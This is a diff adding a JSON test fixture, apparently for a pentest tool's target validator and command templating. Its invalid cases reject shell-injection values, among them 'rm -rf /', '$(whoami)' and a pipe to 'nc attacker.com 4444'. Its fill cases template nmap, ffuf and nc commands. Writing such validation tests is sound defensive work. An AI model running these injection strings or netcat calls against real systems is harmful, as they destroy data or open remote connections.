@@ -1,0 +1,66 @@
+{
+  "valid": [
+    { "kind": "ip", "value": "10.0.0.1" },
+    { "kind": "ip", "value": "2001:db8::1" },
+    { "kind": "cidr", "value": "10.0.0.0/24" },
+    { "kind": "domain", "value": "example.com" },
+    { "kind": "domain", "value": "exa-mple.co" },
+    { "kind": "subdomain", "value": "api.example.com" },
+    { "kind": "subdomain", "value": "a.b.example.com" },
+    { "kind": "url", "value": "https://example.com" },
+    { "kind": "url", "value": "http://example.com/path?x=1" }
+  ],
+  "invalid": [
+    { "kind": "ip", "value": "10.0.0.1%eth0", "reason": "zone suffix forbidden" },
+    { "kind": "ip", "value": "not-an-ip", "reason": "not an ip" },
+    { "kind": "cidr", "value": "10.0.0.0", "reason": "missing prefix length" },
+    { "kind": "domain", "value": "example", "reason": "no tld" },
+    { "kind": "domain", "value": "-example.com", "reason": "leading hyphen label" },
+    { "kind": "subdomain", "value": "example.com", "reason": "only 2 labels" },
+    { "kind": "url", "value": "ftp://example.com", "reason": "scheme not http(s)" },
+    { "kind": "url", "value": "https://user:pass@example.com", "reason": "userinfo forbidden" },
+    { "kind": "ip", "value": "10.0.0.1; rm -rf /", "reason": "shell injection: semicolon" },
+    { "kind": "domain", "value": "example.com && whoami", "reason": "shell injection: ampersand" },
+    { "kind": "domain", "value": "$(whoami).com", "reason": "shell injection: command substitution" },
+    { "kind": "domain", "value": "`whoami`.com", "reason": "shell injection: backtick" },
+    { "kind": "url", "value": "https://example.com|nc attacker.com 4444", "reason": "shell injection: pipe" },
+    { "kind": "domain", "value": "exa\tmple.com", "reason": "control character: tab" },
+    { "kind": "domain", "value": "exa\nmple.com", "reason": "control character: newline" },
+    { "kind": "domain", "value": "exa mple.com", "reason": "space forbidden" },
+    { "kind": "domain", "value": "example.com'", "reason": "shell injection: single quote" },
+    { "kind": "domain", "value": "example.com\"", "reason": "shell injection: double quote" },
+    { "kind": "ip", "value": "10.0.0.1 > /tmp/x", "reason": "shell injection: redirect" },
+    { "kind": "ip", "value": "10.0.0.1*", "reason": "shell injection: glob star" },
+    { "kind": "domain", "value": "exam[ple.com", "reason": "shell injection: bracket" }
+  ],
+  "fill": [
+    {
+      "command": "nmap -sV -p {{PORTS}} {{IP}}",
+      "target": { "kind": "ip", "value": "10.0.0.1" },
+      "settings": {},
+      "filled": "nmap -sV -p 1-1000 10.0.0.1",
+      "unfilled": []
+    },
+    {
+      "command": "ffuf -u {{URL}}/FUZZ -w {{WORDLIST}}",
+      "target": { "kind": "domain", "value": "example.com" },
+      "settings": {},
+      "filled": "ffuf -u https://example.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt",
+      "unfilled": []
+    },
+    {
+      "command": "curl {{URL}} -A {{USER}}",
+      "target": { "kind": "subdomain", "value": "api.example.com" },
+      "settings": {},
+      "filled": "curl https://api.example.com -A {{USER}}",
+      "unfilled": ["USER"]
+    },
+    {
+      "command": "nc {{LHOST}} {{LPORT}}",
+      "target": null,
+      "settings": {},
+      "filled": "nc {{LHOST}} {{LPORT}}",
+      "unfilled": ["LHOST", "LPORT"]
+    }
+  ]
+}
